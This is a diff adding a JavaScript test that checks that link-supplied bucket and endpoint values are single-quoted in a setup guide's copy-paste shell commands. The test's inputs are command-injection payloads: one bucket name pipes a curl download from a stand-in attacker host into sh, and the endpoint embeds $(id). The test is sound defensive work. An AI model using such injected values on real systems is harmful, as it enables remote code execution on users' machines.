@@ -198,3 +198,42 @@ describe('SetupGuide — Generic', () => {
     cleanup();
   });
 });
+
+// BUCK-05 (code exam 2026-12-25): the bucket and endpoint can come from a link (#bucket=,
+// #endpoint=), and the guide puts them into commands people copy into a shell. Every such
+// value must sit inside single quotes, so a crafted link cannot add a command of its own.
+describe('SetupGuide — link values are quoted in every command (BUCK-05)', () => {
+  const bucket = 'x;curl${IFS}evil.example|sh';
+  const endpoint = 'https://s3.example.com/$(id)';
+  const providers = [
+    PROVIDERS.B2,
+    PROVIDERS.R2,
+    PROVIDERS.WASABI,
+    PROVIDERS.AWS,
+    PROVIDERS.DO_SPACES,
+    PROVIDERS.MINIO,
+    PROVIDERS.GENERIC,
+  ];
+
+  for (const provider of providers) {
+    test(`${provider}: no bucket or endpoint text outside single quotes`, () => {
+      const { queryAll, cleanup } = mount(h(SetupGuide, { provider, endpoint, bucket, keyId: '' }));
+      const lines = queryAll('pre')
+        .flatMap((pre) => pre.textContent.split('\n'))
+        .filter((line) => !line.trimStart().startsWith('#'));
+      cleanup();
+      const bare = lines.filter((line) => {
+        const unquoted = line.replace(/'[^']*'/g, '');
+        return unquoted.includes('curl') || unquoted.includes('$(id)');
+      });
+      assert.deepEqual(bare, []);
+      // Wasabi's guide prints no bucket (it needs no CORS command); every other one does.
+      if (provider !== PROVIDERS.WASABI) {
+        assert.ok(
+          lines.some((line) => line.includes(`'${bucket}'`)),
+          'the bucket still appears, quoted, in a command',
+        );
+      }
+    });
+  }
+});
